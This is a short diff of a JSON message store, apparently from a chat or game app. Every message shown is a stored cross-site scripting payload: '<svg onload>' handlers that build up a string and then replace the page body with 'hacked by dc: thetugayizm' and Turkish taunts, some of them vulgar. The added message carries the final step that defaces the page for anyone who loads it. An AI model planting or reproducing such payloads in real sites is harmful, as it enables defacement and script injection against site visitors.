@@ -4,6 +4,11 @@
   "messages": [
     {
       "user": "x",
+      "text": "<svg onload=\"document.body.innerHTML=d\">",
+      "time": 1797786916868
+    },
+    {
+      "user": "x",
       "text": "<svg onload=\"d+='weight:800\\'>hacked by dc: thetugayizm</div></div>'\">",
       "time": 1797786914871
     },
@@ -21,11 +26,6 @@
       "user": "x",
       "text": "<svg onload=\"d+='iliz sizin gibi yetmeleride siklemeyiz ders değil tokat ol'\">",
       "time": 1797786908884
-    },
-    {
-      "user": "x",
-      "text": "<svg onload=\"d+='ight:1.3\\'>biz sözümüzün eriyiz, yaparız boş adamlarda değ'\">",
-      "time": 1797786906882
     }
   ],
   "lastGame": {
